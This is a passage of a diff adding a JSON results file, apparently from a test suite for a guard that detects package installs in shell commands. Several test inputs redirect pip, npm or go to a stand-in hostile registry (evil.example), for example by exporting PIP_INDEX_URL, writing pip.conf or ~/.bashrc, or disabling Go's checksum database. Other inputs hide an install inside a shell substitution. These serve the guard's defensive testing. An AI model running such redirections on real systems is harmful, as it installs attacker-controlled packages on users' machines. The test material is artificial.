+   "text": "${PIP:-pip} install adcandy",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [
+    "pypi local: $(echo install)"
+   ],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [
+    "pypi local: $(echo install)"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pip $(echo install) adcandy",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:adcandy"
+   ],
+   "expected_flags": [
+    "pypi local: pipx reinstall"
+   ],
+   "got": [
+    "pypi:adcandy"
+   ],
+   "got_flags": [
+    "pypi local: pipx reinstall"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pipx reinstall adcandy",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: pipx upgrade-all"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: pipx upgrade-all"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "pipx upgrade-all",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "npm local: npm audit fix"
+   ],
+   "got": [],
+   "got_flags": [
+    "npm local: npm audit fix"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "npm audit fix",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "conda local: conda-lock install conda-lock.yml"
+   ],
+   "got": [],
+   "got_flags": [
+    "conda local: conda-lock install conda-lock.yml"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "conda-lock install -n env conda-lock.yml",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi local: setup.py install"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi local: setup.py install"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "python setup.py build install",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "npm local: yarn"
+   ],
+   "got": [],
+   "got_flags": [
+    "npm local: yarn"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "yarn --network-timeout 600000",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: PIP_EXTRA_INDEX_URL=https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: PIP_EXTRA_INDEX_URL=https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "export PIP_EXTRA_INDEX_URL+=https://evil.example/simple; pip install requests",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: PIP_INDEX_URL=https://evil.example/simple"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: PIP_INDEX_URL=https://evil.example/simple"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "export PIP_'INDEX_URL'=https://evil.example/simple; pip install requests",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:lodash"
+   ],
+   "expected_flags": [
+    "npm remote: npm_config_registry=https://evil.example/"
+   ],
+   "got": [
+    "npm:lodash"
+   ],
+   "got_flags": [
+    "npm remote: npm_config_registry=https://evil.example/"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "npm_config_registry=https://evil.example/ npm install lodash",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "npm:lodash"
+   ],
+   "expected_flags": [
+    "npm remote: --registry https://evil.example/"
+   ],
+   "got": [
+    "npm:lodash"
+   ],
+   "got_flags": [
+    "npm remote: --registry https://evil.example/"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "npm --registry=https://evil.example/ install lodash",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "npm remote: npm config set registry https://evil.example/"
+   ],
+   "got": [],
+   "got_flags": [
+    "npm remote: npm config set registry https://evil.example/"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "npm config set registry https://evil.example/",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "go:example.com/x"
+   ],
+   "expected_flags": [
+    "go remote: GONOSUMDB=*"
+   ],
+   "got": [
+    "go:example.com/x"
+   ],
+   "got_flags": [
+    "go remote: GONOSUMDB=*"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "GONOSUMDB=* go install example.com/x@latest",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [
+    "pypi:requests"
+   ],
+   "expected_flags": [
+    "pypi remote: writes index-url into ~/.config/pip/pip.conf"
+   ],
+   "got": [
+    "pypi:requests"
+   ],
+   "got_flags": [
+    "pypi remote: writes index-url into ~/.config/pip/pip.conf"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "printf '[global]\\nindex-url=https://evil.example/simple\\n' > ~/.config/pip/pip.conf && pip install requests",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [
+    "pypi remote: writes PIP_INDEX_URL into ~/.bashrc"
+   ],
+   "got": [],
+   "got_flags": [
+    "pypi remote: writes PIP_INDEX_URL into ~/.bashrc"
+   ],
+   "group": "uninspectable",
+   "outcome": "exact",
+   "text": "echo 'export PIP_INDEX_URL=https://evil.example/simple' >> ~/.bashrc",
+   "why_added": "an install the review panel of 12 Nov 2026 found passing with no flag, which is now flagged as one the guard cannot vet (fixed in the step that followed)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "git commit -m \"docs: explain the pip install steps\"",
+   "why_added": "a command that names an install in text that no shell runs (a commit message, a search pattern): read as an install before, and blocked (RT-3, the review panel of 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "grep -rn \"pip install\" README.md",
+   "why_added": "a command that names an install in text that no shell runs (a commit message, a search pattern): read as an install before, and blocked (RT-3, the review panel of 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "git commit -am \"go install the linter in CI\"",
+   "why_added": "a command that names an install in text that no shell runs (a commit message, a search pattern): read as an install before, and blocked (RT-3, the review panel of 12 Nov 2026)"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "pip config set global.timeout 60",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "pip config list",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "pip config get global.index-url",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "pip config unset global.index-url",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "poetry source add pypi",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "pdm config pypi.url",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "pdm config --delete pypi.url https://evil.example/simple",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "poetry source show",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "uv run pytest",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "npm run build",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "yarn build",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "poetry run pytest",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "uvx python -c 1",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "poetry install --help",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "cargo build --release",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "go test ./...",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "npm init -y",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "conda activate env",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  },
+  {
+   "added_after_review": "2026-11-10",
+   "expected": [],
+   "expected_flags": [],
+   "got": [],
+   "got_flags": [],
+   "group": "silent",
+   "outcome": "exact",
+   "text": "go run .",
+   "why_added": "a command that installs nothing and must stay silent: the other side of the forms added with it"
+  }
+ ],
+ "outcomes": {
+  "exact": 394
+ },
+ "silent_bypass": [],
+ "total": 394
+}
